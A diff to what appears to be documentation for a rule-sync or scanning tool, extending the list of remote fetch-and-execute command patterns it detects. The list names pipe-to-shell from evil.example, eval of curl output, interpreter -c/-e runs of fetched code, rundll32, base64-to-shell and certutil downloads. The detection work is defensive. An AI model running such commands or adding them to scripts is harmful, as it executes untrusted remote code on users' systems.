@@ -38,9 +38,23 @@ only pipe-to-shell: `curl https://evil.example/x | sh`,
 substitution (`bash <(curl …)`, `source <(curl …)`), `eval`
 of a command substitution (`eval "$(curl …)"`), an
 interpreter `-c` that fetches and execs
-(`python3 -c "exec(urlopen(…).read())"`), a base64 decode
-piped to a shell (`echo … | base64 -d | sh`), and a
+(`python3 -c "exec(urlopen(…).read())"`), an interpreter
+`-c`/`-e` running a fetched command substitution
+(`python3 -c "$(curl …)"`, `node -e "$(curl …)"`,
+`ruby -e "$(curl …)"`, `perl -e "$(curl …)"`), a shell
+`-c` curl-pipe (`/bin/bash -c "curl … | sh"`), an
+`xargs curl … | sh` or `busybox wget … | sh` pipeline,
+`deno run -A https://…`, `deno x npm:…`,
+`yarnpkg dlx …`, `pnpm --package=<pkg> dlx …`,
+`python -m pipx run …`, a clone-and-run line
+(`git clone … && ./repo/run.sh`), a
+`rundll32 url.dll,FileProtocolHandler https://…` opener,
+a base64 decode piped to a shell
+(`echo … | base64 -d | sh`), and a
 `certutil -urlcache …` download all count, fenced or bare.
+Bare install lines (`pip install …`) are not yet in this
+set — a known backlog item, not a clean bill for the
+line; write install guidance as prose beside real rules.
 A prose rule about such a command ("Never run curl … | sh in
 production", "Never eval \"$(curl …)\"") is body and syncs,
 because it does not start with the command. A fenced bare
